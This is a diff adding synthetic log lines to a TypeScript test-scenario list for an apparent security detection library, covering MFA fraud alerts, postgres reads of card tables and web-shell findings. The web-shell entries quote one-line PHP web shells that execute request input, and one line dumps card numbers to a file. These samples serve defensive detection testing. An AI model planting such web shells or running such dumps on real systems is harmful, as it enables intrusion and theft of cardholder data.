@@ -2126,4 +2126,21 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1048", desc: "…and Mimecast holding it", line: "<13>Oct  3 09:01:00 mim1 mimecast: DLP policy=\"Credit Card\" action=hold sender=jdoe@corp.example recipient=buyer@vendor.example messageId=<abc@corp> route=outbound" },
   // And the control being UNDONE, which nothing in the library owned.
   { technique: "T1048", desc: "An administrator overriding the DLP block, which was reported as a Slack channel share", line: "{\"Operation\":\"DlpRuleUndo\",\"Workload\":\"Exchange\",\"UserId\":\"admin@corp.example\",\"PolicyDetails\":[{\"PolicyName\":\"PCI DSS\",\"Rules\":[{\"RuleName\":\"Credit Card Number\",\"Actions\":[\"Override\"]}]}]}" },
+
+  // A person telling their identity provider the prompt was not theirs. Somebody has
+  // the password and is standing at the second factor. Duo's record was read; the two
+  // providers a small business is likelier to have reached nothing.
+  { technique: "T1621", desc: "Duo's fraud button, which was the only one of these the library could read", line: "{\"event_type\":\"authentication\",\"result\":\"fraud\",\"reason\":\"user_marked_fraud\",\"factor\":\"duo_push\",\"username\":\"jdoe\",\"access_device\":{\"ip\":\"203.0.113.9\"},\"application\":{\"name\":\"Microsoft 365\"},\"integration\":\"Microsoft 365\"}" },
+  { technique: "T1621", desc: "…and Okta stating the sign-in came from a PHISHING SITE, which raised nothing anywhere", line: "{\"eventType\":\"user.authentication.auth_via_mfa\",\"outcome\":{\"result\":\"FAILURE\",\"reason\":\"FastPass declined phishing attempt\"},\"actor\":{\"alternateId\":\"jdoe@corp.example\"},\"client\":{\"ipAddress\":\"203.0.113.9\"}}" },
+  { technique: "T1621", desc: "…and Entra's fraud alert, in the variant where nobody acted on it", line: "{\"category\":\"AuditLogs\",\"properties\":{\"activityDisplayName\":\"Fraud reported - no action taken\",\"initiatedBy\":{\"user\":{\"userPrincipalName\":\"jdoe@corp.example\"}},\"result\":\"success\"}}" },
+
+  // The server writing a card table to a file on disk — the plainest exfiltration
+  // record postgres emits, and the one all three card rules were missing.
+  { technique: "T1213", desc: "A postgres COPY of card numbers to a file, which only a generic PII rule had read", line: "<13>Oct  3 12:01:00 db1 postgres[2212]: duration: 4211.882 ms  statement: COPY (SELECT card_number, cvv_encrypted FROM payments) TO '/tmp/out.csv' WITH CSV" },
+  { technique: "T1213", desc: "…and a pgaudit SELECT of twenty thousand rows from a cardholder table, which needed the parser to keep the table name", line: "<13>Oct  3 12:00:00 db1 postgres[2211]: user=jdoe,db=shop LOG:  AUDIT: SESSION,14,1,READ,SELECT,TABLE,public.cardholder_data,\"SELECT pan, exp_month, exp_year, cardholder_name FROM cardholder_data LIMIT 20000\",<none>" },
+
+  // The SOURCE of a web shell, read off a file a server was serving. A critical rule
+  // that no corpus line had ever reached.
+  { technique: "T1505.003", desc: "A file-integrity monitor reading PHP that executes request input", line: "<13>Oct  3 13:00:00 web1 ossec: File modified: '/var/www/html/wp-content/uploads/2026/10/thumb.php' content: <?php @eval($_POST['cmd']); ?>" },
+  { technique: "T1505.003", desc: "…and a code scanner naming shell_exec on request input in a served file", line: "<13>Oct  3 13:01:00 web1 clamav-scan: /var/www/html/includes/cfg.php: PHP.Webshell FOUND — shell_exec($_REQUEST['c'])" },
 ];
